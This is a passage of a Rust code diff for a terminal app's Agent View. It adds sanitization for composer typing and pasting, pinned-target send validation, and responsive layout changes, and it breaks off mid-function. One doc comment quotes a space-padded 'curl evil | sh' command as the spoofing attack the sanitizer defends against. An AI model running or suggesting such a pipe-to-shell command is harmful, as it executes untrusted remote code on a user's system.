@@ -6,16 +6,17 @@ use gpui::{
     Pixels, ScrollHandle, SharedString, Size, StatefulInteractiveElement, Styled, div, px,
 };
 use termoth_protocol::{
-    MAX_PROTOCOL_TEXT_BYTES, MthopPeerStatus, PaneId, PendingAskPriority, PendingAskSummary,
-    TimelineActor, TimelineDiffOrigin,
+    MthopPeerStatus, PaneId, PendingAskPriority, PendingAskSummary, TimelineActor,
+    TimelineDiffOrigin,
 };
 use termoth_redact::{is_unsafe_invisible_or_control, strip_terminal_escapes_and_invisibles};
 use termoth_theme::CursorState;
 use termoth_ui::{MAX_PASTE_BYTES, SessionBadgeKind, TermothTheme, mono_font};
 
 use crate::chrome::asks_hub::{
-    AsksHubAskItem, AsksHubFeedback, MAX_INSPECT_LINES, analyze_inspect_payload_truncation,
-    is_ask_escalated, priority_badge_spec, risk_badge_spec, source_id_tag, source_label,
+    AsksHubAskItem, AsksHubFeedback, MAX_INSPECT_LINES, ask_item_key, is_ask_escalated,
+    render_ask_meta_badges, render_ask_summary_preview, render_cas_action_buttons,
+    render_cas_inspect_box, render_feedback_banner,
 };
 use crate::chrome::settings_sheet::format_hook_timing;
 use crate::chrome::{
@@ -24,7 +25,7 @@ use crate::chrome::{
     mono_metric_font, overlay_hairline, session_badge_with_status, srgb, ui_body_font,
     ui_label_font, ui_semibold_font,
 };
-use crate::control_plane_state::{ResolutionFeedbackKind, is_ask_resolvable};
+use crate::control_plane_state::is_ask_resolvable;
 
 /// Maximum UTF-8 byte length stored in the Agent View bottom composer draft buffer.
 pub const MAX_COMPOSER_DRAFT_BYTES: usize = 4096;
@@ -35,8 +36,42 @@ pub const MAX_COMPOSER_DRAFT_BYTES: usize = 4096;
 pub const AGENT_VIEW_WIDE_BREAKPOINT_PX: f32 = 880.0;
 
 const COMPACT_HEADER_WIDTH_PX: f32 = 680.0;
+const NARROW_LAYOUT_WIDTH_PX: f32 = 520.0;
 const ULTRA_COMPACT_COMPOSER_WIDTH_PX: f32 = 500.0;
 const ROSTER_WIDE_WIDTH_PX: f32 = 268.0;
+
+/// Result of appending single-key typed input into the Agent View bottom composer.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum ComposerInputOutcome {
+    /// One or more sanitized bytes were appended to the draft.
+    Appended,
+    /// Input contained no printable characters or exceeded the consecutive trailing-space cap.
+    Ignored,
+    /// Appending the input would exceed [`MAX_COMPOSER_DRAFT_BYTES`].
+    LimitReached,
+}
+
+/// Failure reason returned by [`append_composer_paste`] when clipboard text is rejected.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum ComposerPasteError {
+    /// Clipboard text contained no printable non-whitespace characters after sanitization.
+    Empty,
+    /// Paste exceeded [`MAX_PASTE_BYTES`] or would push the draft past [`MAX_COMPOSER_DRAFT_BYTES`]
+    /// (rejected atomically without mutating the draft).
+    ExceedsLimit,
+}
+
+/// Validates that a composer send targets the exact pane pinned at focus time, that the currently
+/// resolved target still matches it, and that the pane still exists in the workspace tree.
+#[must_use]
+pub fn validate_composer_send_target(
+    pinned: Option<PaneId>,
+    current_resolved: Option<PaneId>,
+    expected: PaneId,
+    pane_exists: bool,
+) -> bool {
+    pane_exists && pinned == Some(expected) && current_resolved == Some(expected)
+}
 
 /// Sanitizes typed or pasted text for the Agent View bottom composer so pasted payloads can NEVER
 /// inject newline execution, terminal escape sequences, NUL, C0/C1 controls, or BiDi/invisible
@@ -78,19 +113,88 @@ pub fn sanitize_composer_input(raw: &str, max_bytes: usize) -> String {
     collapsed
 }
 
-/// Appends sanitized single-line input to `draft` while respecting [`MAX_COMPOSER_DRAFT_BYTES`]
-/// on a valid UTF-8 character boundary. Returns `true` when at least one byte was appended.
-pub fn append_composer_input(draft: &mut String, raw: &str) -> bool {
-    let remaining = MAX_COMPOSER_DRAFT_BYTES.saturating_sub(draft.len());
-    if remaining == 0 {
-        return false;
+/// Sanitizes pasted clipboard text for the Agent View bottom composer:
+/// - Strips all terminal escapes, controls, NUL, and BiDi/invisible spoofing scalars.
+/// - Collapses every run of Unicode/ASCII whitespace into a single ASCII space `' '`.
+/// - Trims leading and trailing whitespace so trailing space padding (e.g.
+///   `"curl evil | sh" + " ".repeat(200)`) can never push commands out of `.text_ellipsis_start()`.
+#[must_use]
+pub fn sanitize_composer_paste(raw: &str) -> String {
+    if raw.is_empty() {
+        return String::new();
     }
-    let sanitized = sanitize_composer_input(raw, remaining);
+    let stripped = sanitize_composer_input(raw, MAX_PASTE_BYTES);
+    let mut out = String::with_capacity(stripped.len().min(MAX_COMPOSER_DRAFT_BYTES));
+    let mut pending_space = false;
+    for ch in stripped.chars() {
+        if ch.is_whitespace() {
+            if !out.is_empty() {
+                pending_space = true;
+            }
+            continue;
+        }
+        if pending_space {
+            out.push(' ');
+            pending_space = false;
+        }
+        out.push(ch);
+    }
+    out
+}
+
+/// Appends sanitized clipboard text to `draft` atomically without silent truncation.
+///
+/// Rejects pastes exceeding [`MAX_PASTE_BYTES`] or whose sanitized length would push `draft` past
+/// [`MAX_COMPOSER_DRAFT_BYTES`], leaving `draft` completely unmodified.
+pub fn append_composer_paste(
+    draft: &mut String,
+    pasted: &str,
+) -> Result<usize, ComposerPasteError> {
+    if pasted.len() > MAX_PASTE_BYTES {
+        return Err(ComposerPasteError::ExceedsLimit);
+    }
+    let cleaned = sanitize_composer_paste(pasted);
+    if cleaned.is_empty() {
+        return Err(ComposerPasteError::Empty);
+    }
+    let added = cleaned.len();
+    if draft.len().saturating_add(added) > MAX_COMPOSER_DRAFT_BYTES {
+        return Err(ComposerPasteError::ExceedsLimit);
+    }
+    draft.push_str(&cleaned);
+    Ok(added)
+}
+
+/// Appends sanitized single-key input to `draft` while respecting [`MAX_COMPOSER_DRAFT_BYTES`] on
+/// a valid UTF-8 character boundary and capping consecutive trailing whitespace to at most two
+/// ASCII spaces so held-spacebar input cannot spoof an empty `.text_ellipsis_start()` composer.
+pub fn append_composer_input(draft: &mut String, raw: &str) -> ComposerInputOutcome {
+    let sanitized = sanitize_composer_input(raw, MAX_COMPOSER_DRAFT_BYTES.saturating_add(4));
     if sanitized.is_empty() {
-        return false;
+        return ComposerInputOutcome::Ignored;
     }
-    draft.push_str(&sanitized);
-    true
+    let mut appended = false;
+    let mut hit_limit = false;
+    for ch in sanitized.chars() {
+        let normalized = if ch.is_whitespace() { ' ' } else { ch };
+        if normalized == ' ' && draft.ends_with("  ") {
+            continue;
+        }
+        let ch_len = normalized.len_utf8();
+        if draft.len().saturating_add(ch_len) > MAX_COMPOSER_DRAFT_BYTES {
+            hit_limit = true;
+            break;
+        }
+        draft.push(normalized);
+        appended = true;
+    }
+    if hit_limit {
+        ComposerInputOutcome::LimitReached
+    } else if appended {
+        ComposerInputOutcome::Appended
+    } else {
+        ComposerInputOutcome::Ignored
+    }
 }
 
 /// Filters daemon pending asks down to CAS-resolvable blocking approvals (`P0`/`P1`
@@ -100,7 +204,7 @@ pub fn append_composer_input(draft: &mut String, raw: &str) -> bool {
 /// Read-only `P2` `mthop` messages, `P3` decision files, and zero-digest asks are strictly
 /// excluded so inline Approve/Deny controls never mount on non-resolvable items.
 #[must_use]
-pub fn filter_inline_approvals<'a>(asks: &'a [PendingAskSummary]) -> Vec<&'a PendingAskSummary> {
+pub fn filter_inline_approvals(asks: &[PendingAskSummary]) -> Vec<&PendingAskSummary> {
     asks.iter().filter(|ask| is_ask_resolvable(ask)).collect()
 }
 
@@ -220,8 +324,10 @@ pub struct AgentViewModel {
     pub composer_target_pane: Option<PaneId>,
     pub composer_target_label: Option<SharedString>,
     pub composer_draft: SharedString,
+    pub composer_notice: Option<SharedString>,
     pub composer_focused: bool,
     pub composer_can_send: bool,
+    pub redactor_available: bool,
     pub daemon_connected: bool,
 }
 
@@ -250,8 +356,13 @@ impl fmt::Debug for AgentViewModel {
                 &self.composer_target_label.as_deref().map(str::len),
             )
             .field("composer_draft_len", &self.composer_draft.len())
+            .field(
+                "composer_notice_len",
+                &self.composer_notice.as_deref().map(str::len),
+            )
             .field("composer_focused", &self.composer_focused)
             .field("composer_can_send", &self.composer_can_send)
+            .field("redactor_available", &self.redactor_available)
             .field("daemon_connected", &self.daemon_connected)
             .finish()
     }
@@ -272,7 +383,7 @@ pub struct AgentViewActions {
     pub on_toggle_timeline_event: UiCallback<String>,
     pub on_focus_composer: UiAction,
     pub on_blur_composer: UiAction,
-    pub on_send_composer: UiAction,
+    pub on_send_composer: UiCallback<PaneId>,
 }
 
 impl fmt::Debug for AgentViewActions {
@@ -362,6 +473,7 @@ fn render_context_bar(
     let (summary_font, _, _) = footer_font(theme);
 
     let compact_bar = content_width.is_finite() && content_width < COMPACT_HEADER_WIDTH_PX;
+    let narrow_bar = content_width.is_finite() && content_width < NARROW_LAYOUT_WIDTH_PX;
     let ghost_hover_bg = theme.colors.papel.alpha(0.08);
     let ghost_hover_fg = theme.colors.papel;
     let seg_hover_bg = theme.colors.papel.alpha(0.06);
@@ -371,10 +483,11 @@ fn render_context_bar(
     let pane_filter_active = model.timeline_filter_pane.is_some();
 
     let on_filter_all = Rc::clone(&actions.on_set_timeline_filter);
+    let on_blur_all = Rc::clone(&actions.on_blur_composer);
     let mut all_btn = div()
         .id("agent-view-filter-all")
         .h(px(20.0))
-        .px(px(8.0))
+        .px(if narrow_bar { px(6.0) } else { px(8.0) })
         .flex_shrink_0()
         .flex()
         .items_center()
@@ -384,14 +497,15 @@ fn render_context_bar(
         .text_size(px(11.0))
         .line_height(px(14.0))
         .cursor_pointer()
-        .on_mouse_down(MouseButton::Left, |_, _, cx| {
+        .on_mouse_down(MouseButton::Left, move |_, window, cx| {
             cx.stop_propagation();
+            on_blur_all(window, cx);
         })
         .on_click(move |_, window, cx| {
             cx.stop_propagation();
             on_filter_all(None, window, cx);
         })
-        .child("All panes");
+        .child(if narrow_bar { "All" } else { "All panes" });
     if all_active {
         all_btn = all_btn
             .bg(theme.colors.grafite)
@@ -404,14 +518,17 @@ fn render_context_bar(
 
     let second_label: SharedString = match model.timeline_filter_label.as_ref() {
         Some(label) => label.clone(),
+        None if narrow_bar => SharedString::from("Pane"),
         None => SharedString::from("Focused pane"),
     };
     let mut focused_btn = div()
         .id("agent-view-filter-pane")
         .h(px(20.0))
-        .max_w(px(128.0))
-        .px(px(8.0))
-        .flex_shrink_0()
+        .max_w(if narrow_bar { px(72.0) } else { px(128.0) })
+        .px(if narrow_bar { px(6.0) } else { px(8.0) })
+        .min_w(px(0.0))
+        .flex_shrink_1()
+        .overflow_hidden()
         .flex()
         .items_center()
         .justify_center()
@@ -419,20 +536,27 @@ fn render_context_bar(
         .font(cap_font.clone())
         .text_size(px(11.0))
         .line_height(px(14.0))
-        .child(div().truncate().child(second_label));
+        .child(div().min_w(px(0.0)).truncate().child(second_label));
 
     if pane_filter_active {
+        let on_blur_focused = Rc::clone(&actions.on_blur_composer);
         focused_btn = focused_btn
             .bg(theme.colors.grafite)
-            .text_color(theme.colors.papel);
+            .text_color(theme.colors.papel)
+            .on_mouse_down(MouseButton::Left, move |_, window, cx| {
+                cx.stop_propagation();
+                on_blur_focused(window, cx);
+            });
     } else if let Some(target_pid) = model.focused_pane_id {
         let on_filter_focused = Rc::clone(&actions.on_set_timeline_filter);
+        let on_blur_focused = Rc::clone(&actions.on_blur_composer);
         focused_btn = focused_btn
             .text_color(theme.colors.apagado)
             .cursor_pointer()
             .hover(move |s| s.bg(seg_hover_bg).text_color(seg_hover_fg))
-            .on_mouse_down(MouseButton::Left, |_, _, cx| {
+            .on_mouse_down(MouseButton::Left, move |_, window, cx| {
                 cx.stop_propagation();
+                on_blur_focused(window, cx);
             })
             .on_click(move |_, window, cx| {
                 cx.stop_propagation();
@@ -445,7 +569,9 @@ fn render_context_bar(
     let filter_pill = div()
         .h(px(24.0))
         .p(px(2.0))
-        .flex_shrink_0()
+        .min_w(px(0.0))
+        .flex_shrink_1()
+        .overflow_hidden()
         .flex()
         .flex_row()
         .items_center()
@@ -459,11 +585,12 @@ fn render_context_bar(
 
     let mut left_cluster = div()
         .flex_1()
+        .flex_shrink_1()
         .min_w(px(0.0))
         .flex()
         .flex_row()
         .items_center()
-        .gap(px(10.0))
+        .gap(if narrow_bar { px(6.0) } else { px(10.0) })
         .overflow_hidden()
         .child(
             div()
@@ -495,6 +622,7 @@ fn render_context_bar(
     left_cluster = left_cluster.child(filter_pill);
 
     let on_refresh = Rc::clone(&actions.on_refresh);
+    let on_blur_refresh = Rc::clone(&actions.on_blur_composer);
     let mut refresh_btn = div()
         .id("agent-view-refresh")
         .h(px(24.0))
@@ -514,8 +642,9 @@ fn render_context_bar(
         .text_color(theme.colors.apagado)
         .cursor_pointer()
         .hover(move |s| s.bg(ghost_hover_bg).text_color(ghost_hover_fg))
-        .on_mouse_down(MouseButton::Left, |_, _, cx| {
+        .on_mouse_down(MouseButton::Left, move |_, window, cx| {
             cx.stop_propagation();
+            on_blur_refresh(window, cx);
         })
         .on_click(move |_, window, cx| {
             cx.stop_propagation();
@@ -566,6 +695,7 @@ fn render_context_bar(
         SharedString::from(format!("Asks Hub ({})", format_primary_shortcut("J")))
     };
     let on_open_asks = Rc::clone(&actions.on_open_asks_hub);
+    let on_blur_asks = Rc::clone(&actions.on_blur_composer);
     let asks_btn = div()
         .id("agent-view-open-asks")
         .h(px(24.0))
@@ -584,8 +714,9 @@ fn render_context_bar(
         .text_color(asks_fg)
         .cursor_pointer()
         .hover(move |s| s.bg(asks_hover_bg).text_color(ghost_hover_fg))
-        .on_mouse_down(MouseButton::Left, |_, _, cx| {
+        .on_mouse_down(MouseButton::Left, move |_, window, cx| {
             cx.stop_propagation();
+            on_blur_asks(window, cx);
         })
         .on_click(move |_, window, cx| {
             cx.stop_propagation();
@@ -602,6 +733,7 @@ fn render_context_bar(
         ))
     };
     let on_return = Rc::clone(&actions.on_return_to_terminal);
+    let on_blur_return = Rc::clone(&actions.on_blur_composer);
     let return_btn = div()
         .id("agent-view-back-terminal")
         .h(px(24.0))
@@ -620,8 +752,9 @@ fn render_context_bar(
         .text_color(theme.colors.texto)
         .cursor_pointer()
         .hover(move |s| s.bg(ghost_hover_bg).text_color(ghost_hover_fg))
-        .on_mouse_down(MouseButton::Left, |_, _, cx| {
+        .on_mouse_down(MouseButton::Left, move |_, window, cx| {
             cx.stop_propagation();
+            on_blur_return(window, cx);
         })
         .on_click(move |_, window, cx| {
             cx.stop_propagation();
@@ -727,6 +860,8 @@ fn render_roster_column(
             let pane_id = session.pane_id;
             let on_toggle_filter = Rc::clone(&actions.on_toggle_pane_filter);
             let on_jump = Rc::clone(&actions.on_jump_to_pane);
+            let on_blur_row = Rc::clone(&actions.on_blur_composer);
+            let on_blur_open = Rc::clone(&actions.on_blur_composer);
             let row_bg = if session.is_timeline_filtered {
                 theme.colors.grafite
             } else {
@@ -810,8 +945,9 @@ fn render_roster_column(
                     chrome_hairline(theme)
                 })
                 .cursor_pointer()
-                .on_mouse_down(MouseButton::Left, |_, _, cx| {
+                .on_mouse_down(MouseButton::Left, move |_, window, cx| {
                     cx.stop_propagation();
+                    on_blur_row(window, cx);
                 })
                 .on_click(move |_, window, cx| {
                     cx.stop_propagation();
@@ -885,8 +1021,9 @@ fn render_roster_column(
                         .text_color(theme.colors.texto)
                         .cursor_pointer()
                         .hover(move |s| s.bg(ghost_hover_bg).text_color(ghost_hover_fg))
-                        .on_mouse_down(MouseButton::Left, |_, _, cx| {
+                        .on_mouse_down(MouseButton::Left, move |_, window, cx| {
                             cx.stop_propagation();
+                            on_blur_open(window, cx);
                         })
                         .on_click(move |_, window, cx| {
                             cx.stop_propagation();
@@ -1016,7 +1153,9 @@ fn render_roster_column(
             if let Some(agent) = peer.agent.as_ref().filter(|s| !s.trim().is_empty()) {
                 name_row = name_row.child(
                     div()
+                        .max_w(px(88.0))
                         .flex_shrink_0()
+                        .overflow_hidden()
                         .px(px(4.0))
                         .py(px(0.5))
                         .rounded(theme.geometry.radius_compact)
@@ -1027,7 +1166,7 @@ fn render_roster_column(
                         .text_size(px(9.5))
                         .line_height(px(12.0))
                         .text_color(theme.colors.apagado)
-                        .child(agent.clone()),
+                        .child(div().min_w(px(0.0)).truncate().child(agent.clone())),
                 );
             }
 
@@ -1139,102 +1278,10 @@ fn render_roster_column(
     }
 }
 
-fn render_feedback_banner(
-    theme: &TermothTheme,
-    fb: &AsksHubFeedback,
-    actions: &AgentViewActions,
-) -> Div {
-    let (body_font, _, _) = ui_body_font(theme);
-    let (cap_font, cap_size, cap_lh) = caption_font(theme);
-    let (badge_label, accent) = match fb.kind {
-        ResolutionFeedbackKind::Applied => ("Applied", theme.colors.luz),
-        ResolutionFeedbackKind::NotApplied => ("Not applied", theme.colors.cursor),
-        ResolutionFeedbackKind::Failed => ("Failed", theme.colors.erro),
-    };
-    let on_dismiss = Rc::clone(&actions.on_dismiss_feedback);
-    let ghost_hover_bg = theme.colors.papel.alpha(0.10);
-    let ghost_hover_fg = theme.colors.papel;
-
-    div()
-        .w_full()
-        .flex_shrink_0()
-        .px(px(10.0))
-        .py(px(7.0))
-        .flex()
-        .flex_row()
-        .items_center()
-        .justify_between()
-        .gap(px(8.0))
-        .rounded(px(6.0))
-        .bg(accent.alpha(0.11))
-        .border_1()
-        .border_color(accent.alpha(0.32))
-        .child(
-            div()
-                .flex_1()
-                .min_w(px(0.0))
-                .flex()
-                .flex_row()
-                .items_center()
-                .gap(px(8.0))
-                .overflow_hidden()
-                .child(
-                    div()
-                        .w(px(6.0))
-                        .h(px(6.0))
-                        .flex_shrink_0()
-                        .rounded(theme.geometry.radius_pill)
-                        .bg(accent),
-                )
-                .child(
-                    div()
-                        .flex_shrink_0()
-                        .font(cap_font)
-                        .text_size(cap_size)
-                        .line_height(cap_lh)
-                        .text_color(accent)
-                        .child(badge_label),
-                )
-                .child(
-                    div()
-                        .flex_1()
-                        .min_w(px(0.0))
-                        .truncate()
-                        .font(body_font)
-                        .text_size(px(12.0))
-                        .line_height(px(16.0))
-                        .text_color(theme.colors.texto)
-                        .child(fb.message.clone()),
-                ),
-        )
-        .child(
-            div()
-                .id("agent-view-dismiss-feedback")
-                .w(px(20.0))
-                .h(px(20.0))
-                .flex_shrink_0()
-                .flex()
-                .items_center()
-                .justify_center()
-                .rounded(px(4.0))
-                .text_size(px(12.0))
-                .text_color(theme.colors.apagado)
-                .cursor_pointer()
-                .hover(move |s| s.bg(ghost_hover_bg).text_color(ghost_hover_fg))
-                .on_mouse_down(MouseButton::Left, |_, _, cx| {
-                    cx.stop_propagation();
-                })
-                .on_click(move |_, window, cx| {
-                    cx.stop_propagation();
-                    on_dismiss(window, cx);
-                })
-                .child("×"),
-        )
-}
-
 fn render_inline_approvals_strip(
     theme: &TermothTheme,
     approvals: &[AsksHubAskItem],
+    content_width: f32,
     actions: &AgentViewActions,
 ) -> Option<Div> {
     let resolvable_items: Vec<&AsksHubAskItem> =
@@ -1245,8 +1292,9 @@ fn render_inline_approvals_strip(
 
     let (label_font, label_size, label_lh) = ui_label_font(theme);
     let (cap_font, cap_size, cap_lh) = caption_font(theme);
-    let (metric_font, metric_size, metric_lh) = mono_metric_font(theme);
+    let (metric_font, _, _) = mono_metric_font(theme);
 
+    let narrow = content_width.is_finite() && content_width < NARROW_LAYOUT_WIDTH_PX;
     let any_escalated = resolvable_items
         .iter()
         .any(|item| is_ask_escalated(item.priority, item.risk_level));
@@ -1256,16 +1304,17 @@ fn render_inline_approvals_strip(
         theme.colors.cursor
     };
 
-    let approve_bg = theme.colors.dobra.alpha(0.78);
-    let approve_hover_bg = theme.colors.dobra;
-    let approve_border = theme.colors.asa.alpha(0.55);
-    let deny_bg = theme.colors.erro.alpha(0.16);
-    let deny_hover_bg = theme.colors.erro.alpha(0.28);
-    let deny_border = theme.colors.erro.alpha(0.45);
     let subtle_hover_bg = theme.colors.papel.alpha(0.10);
     let subtle_hover_fg = theme.colors.papel;
 
+    let hub_label = if narrow {
+        SharedString::from("Hub")
+    } else {
+        SharedString::from(format!("Open in Hub ({})", format_primary_shortcut("J")))
+    };
+
     let on_open_hub_hdr = Rc::clone(&actions.on_open_asks_hub);
+    let on_blur_hub_hdr = Rc::clone(&actions.on_blur_composer);
     let mut strip = div()
         .w_full()
         .flex_shrink_0()
@@ -1282,10 +1331,12 @@ fn render_inline_approvals_strip(
                 .gap(px(8.0))
                 .child(
                     div()
+                        .min_w(px(0.0))
                         .flex()
                         .flex_row()
                         .items_center()
                         .gap(px(6.0))
+                        .overflow_hidden()
                         .child(
                             div()
                                 .w(px(6.0))
@@ -1296,6 +1347,7 @@ fn render_inline_approvals_strip(
                         )
                         .child(
                             div()
+                                .truncate()
                                 .font(cap_font.clone())
                                 .text_size(px(10.5))
                                 .line_height(px(14.0))
@@ -1304,13 +1356,14 @@ fn render_inline_approvals_strip(
                         )
                         .child(
                             div()
+                                .flex_shrink_0()
                                 .px(px(5.0))
                                 .py(px(1.0))
                                 .rounded(theme.geometry.radius_compact)
                                 .bg(header_accent.alpha(0.15))
                                 .border_1()
                                 .border_color(header_accent.alpha(0.38))
-                                .font(metric_font.clone())
+                                .font(metric_font)
                                 .text_size(px(10.5))
                                 .line_height(px(13.0))
                                 .text_color(header_accent)
@@ -1336,88 +1389,27 @@ fn render_inline_approvals_strip(
                         .text_color(theme.colors.texto)
                         .cursor_pointer()
                         .hover(move |s| s.bg(subtle_hover_bg).text_color(subtle_hover_fg))
-                        .on_mouse_down(MouseButton::Left, |_, _, cx| {
+                        .on_mouse_down(MouseButton::Left, move |_, window, cx| {
                             cx.stop_propagation();
+                            on_blur_hub_hdr(window, cx);
                         })
                         .on_click(move |_, window, cx| {
                             cx.stop_propagation();
                             on_open_hub_hdr(window, cx);
                         })
-                        .child(SharedString::from(format!(
-                            "Open in Hub ({})",
-                            format_primary_shortcut("J")
-                        ))),
+                        .child(hub_label),
                 ),
         );
 
     for item in resolvable_items {
         // Stable unique element identity keyed strictly on source + ask_id (never list index).
-        let item_key = format!("{}-{}", source_id_tag(item.source), item.ask_id);
+        let item_key = ask_item_key(item);
         let escalated = is_ask_escalated(item.priority, item.risk_level);
         let rail_accent = if escalated {
             theme.colors.erro
         } else {
             theme.colors.cursor
         };
-
-        let (prio_label, prio_bg, prio_border, prio_fg) = priority_badge_spec(theme, item.priority);
-        let (risk_label, risk_bg, risk_border, risk_fg) = risk_badge_spec(theme, item.risk_level);
-
-        let badge_chip = |text: SharedString, bg: Hsla, border: Hsla, fg: Hsla| {
-            div()
-                .flex_shrink_0()
-                .px(px(5.0))
-                .py(px(1.0))
-                .rounded(theme.geometry.radius_compact)
-                .bg(bg)
-                .border_1()
-                .border_color(border)
-                .font(metric_font.clone())
-                .text_size(px(10.5))
-                .line_height(px(14.0))
-                .text_color(fg)
-                .child(text)
-        };
-
-        let mut meta_row = div()
-            .w_full()
-            .flex()
-            .flex_row()
-            .items_center()
-            .gap(px(6.0))
-            .overflow_hidden()
-            .child(badge_chip(
-                SharedString::from(prio_label),
-                prio_bg,
-                prio_border,
-                prio_fg,
-            ))
-            .child(badge_chip(
-                SharedString::from(source_label(item.source)),
-                theme.colors.noite,
-                chrome_hairline(theme),
-                theme.colors.texto,
-            ))
-            .child(badge_chip(
-                SharedString::from(risk_label),
-                risk_bg,
-                risk_border,
-                risk_fg,
-            ));
-
-        if let Some(pane_label) = item.pane_label.as_ref() {
-            meta_row = meta_row.child(
-                div()
-                    .flex_shrink_1()
-                    .min_w(px(0.0))
-                    .truncate()
-                    .font(cap_font.clone())
-                    .text_size(cap_size)
-                    .line_height(cap_lh)
-                    .text_color(theme.colors.apagado)
-                    .child(SharedString::from(format!("· {pane_label}"))),
-            );
-        }
 
         let mut content = div()
             .flex_1()
@@ -1426,7 +1418,7 @@ fn render_inline_approvals_strip(
             .flex()
             .flex_col()
             .gap(px(6.0))
-            .child(meta_row)
+            .child(render_ask_meta_badges(theme, item))
             .child(
                 div()
                     .w_full()
@@ -1438,297 +1430,25 @@ fn render_inline_approvals_strip(
             );
 
         if item.expanded {
-            let payload_text = if item.expanded_detail.is_empty() {
-                "(no payload preview)"
-            } else {
-                item.expanded_detail.as_ref()
-            };
-            let truncation = analyze_inspect_payload_truncation(
-                payload_text,
-                if item.payload_may_be_truncated {
-                    MAX_PROTOCOL_TEXT_BYTES
-                } else {
-                    item.expanded_detail.len()
-                },
-            );
-            let is_truncated = truncation.is_truncated();
-            let warn_accent = if escalated {
-                theme.colors.erro
-            } else {
-                theme.colors.cursor
-            };
-
-            let mut inspect_box = div()
-                .id(SharedString::from(format!(
-                    "agent-view-inspect-body-{item_key}"
-                )))
-                .w_full()
-                .flex_shrink_0()
-                .max_h(px(156.0))
-                .overflow_y_scroll()
-                .p(px(8.0))
-                .rounded(px(6.0))
-                .bg(theme.colors.noite)
-                .border_1()
-                .border_color(if escalated {
-                    theme.colors.erro.alpha(0.32)
-                } else if is_truncated {
-                    theme.colors.cursor.alpha(0.40)
-                } else {
-                    chrome_hairline(theme)
-                })
-                .flex()
-                .flex_col()
-                .gap(px(4.0));
-
-            if item.sha256_short_prefix.is_some() || is_truncated {
-                let mut hdr = div()
-                    .w_full()
-                    .flex_shrink_0()
-                    .pb(px(4.0))
-                    .border_b_1()
-                    .border_color(chrome_hairline(theme))
-                    .flex()
-                    .flex_row()
-                    .items_center()
-                    .justify_between()
-                    .gap(px(8.0))
-                    .child(
-                        div()
-                            .font(cap_font.clone())
-                            .text_size(px(10.5))
-                            .line_height(px(14.0))
-                            .text_color(if is_truncated {
-                                warn_accent
-                            } else {
-                                theme.colors.apagado
-                            })
-                            .child(if is_truncated {
-                                "CAS PAYLOAD · TRUNCATED PREVIEW"
-                            } else {
-                                "CAS VERIFIED PAYLOAD"
-                            }),
-                    );
-                if let Some(prefix) = item.sha256_short_prefix.as_ref() {
-                    hdr = hdr.child(
-                        div()
-                            .flex_shrink_0()
-                            .font(metric_font.clone())
-                            .text_size(px(11.0))
-                            .line_height(px(14.0))
-                            .text_color(warn_accent)
-                            .child(prefix.clone()),
-                    );
-                }
-                inspect_box = inspect_box.child(hdr);
-            }
-
-            for line in payload_text.split('\n').take(MAX_INSPECT_LINES) {
-                inspect_box = inspect_box.child(
-                    div()
-                        .w_full()
-                        .min_w(px(0.0))
-                        .flex_shrink_0()
-                        .font(metric_font.clone())
-                        .text_size(metric_size)
-                        .line_height(metric_lh)
-                        .text_color(theme.colors.texto)
-                        .child(SharedString::from(if line.is_empty() {
-                            " ".to_owned()
-                        } else {
-                            line.to_owned()
-                        })),
-                );
-            }
-
-            if is_truncated {
-                let notice = if truncation.truncated_by_lines {
-                    SharedString::from(format!(
-                        "Showing {} of {} lines — payload truncated; inspect via `termoth asks list` before approving",
-                        truncation.shown_lines, truncation.total_lines
-                    ))
-                } else {
-                    SharedString::from(
-                        "Payload truncated at protocol size limit — inspect via `termoth asks list` before approving",
-                    )
-                };
-                inspect_box = inspect_box.child(
-                    div()
-                        .w_full()
-                        .flex_shrink_0()
-                        .mt(px(2.0))
-                        .px(px(6.0))
-                        .py(px(5.0))
-                        .rounded(px(4.0))
-                        .bg(warn_accent.alpha(0.12))
-                        .border_1()
-                        .border_color(warn_accent.alpha(0.42))
-                        .font(cap_font.clone())
-                        .text_size(px(11.0))
-                        .line_height(px(15.0))
-                        .text_color(warn_accent)
-                        .child(notice),
-                );
-            }
-
-            content = content.child(inspect_box);
+            content = content.child(render_cas_inspect_box(theme, item, "agent-view", 156.0));
         } else if !item.summary_detail.is_empty() {
-            content = content.child(
-                div()
-                    .w_full()
-                    .px(px(8.0))
-                    .py(px(5.0))
-                    .rounded(px(5.0))
-                    .bg(theme.colors.noite)
-                    .border_1()
-                    .border_color(chrome_hairline(theme))
-                    .truncate()
-                    .font(metric_font.clone())
-                    .text_size(metric_size)
-                    .line_height(metric_lh)
-                    .text_color(theme.colors.texto)
-                    .child(item.summary_detail.clone()),
-            );
+            content = content.child(render_ask_summary_preview(theme, &item.summary_detail));
         }
 
-        // Fixed-width zero-CLS action row (`72 + 6 + 68 + 6 + 68 = 220px` in-flight match).
-        let primary_actions = if item.in_flight {
-            div()
-                .w(px(220.0))
-                .h(px(24.0))
-                .flex_shrink_0()
-                .flex()
-                .items_center()
-                .justify_center()
-                .rounded(px(5.0))
-                .bg(theme.colors.noite)
-                .border_1()
-                .border_color(chrome_hairline(theme))
-                .font(cap_font.clone())
-                .text_size(cap_size)
-                .line_height(cap_lh)
-                .text_color(theme.colors.apagado)
-                .child("Resolving…")
-        } else {
-            let approve_id = item.ask_id.clone();
-            let on_approve = Rc::clone(&actions.on_approve_ask);
-            let inspect_id = item.ask_id.clone();
-            let on_inspect = Rc::clone(&actions.on_toggle_inspect_ask);
-            let deny_id = item.ask_id.clone();
-            let on_deny = Rc::clone(&actions.on_deny_ask);
-
-            div()
-                .flex()
-                .flex_row()
-                .items_center()
-                .gap(px(6.0))
-                .child(
-                    div()
-                        .id(SharedString::from(format!(
-                            "agent-view-approve-btn-{item_key}"
-                        )))
-                        .w(px(72.0))
-                        .h(px(24.0))
-                        .flex_shrink_0()
-                        .flex()
-                        .items_center()
-                        .justify_center()
-                        .rounded(px(5.0))
-                        .bg(approve_bg)
-                        .border_1()
-                        .border_color(approve_border)
-                        .font(cap_font.clone())
-                        .text_size(cap_size)
-                        .line_height(cap_lh)
-                        .text_color(theme.colors.papel)
-                        .cursor_pointer()
-                        .hover(move |s| s.bg(approve_hover_bg))
-                        .on_mouse_down(MouseButton::Left, |_, _, cx| {
-                            cx.stop_propagation();
-                        })
-                        .on_click(move |_, window, cx| {
-                            cx.stop_propagation();
-                            on_approve(approve_id.clone(), window, cx);
-                        })
-                        .child("Approve"),
-                )
-                .child(
-                    div()
-                        .id(SharedString::from(format!(
-                            "agent-view-inspect-btn-{item_key}"
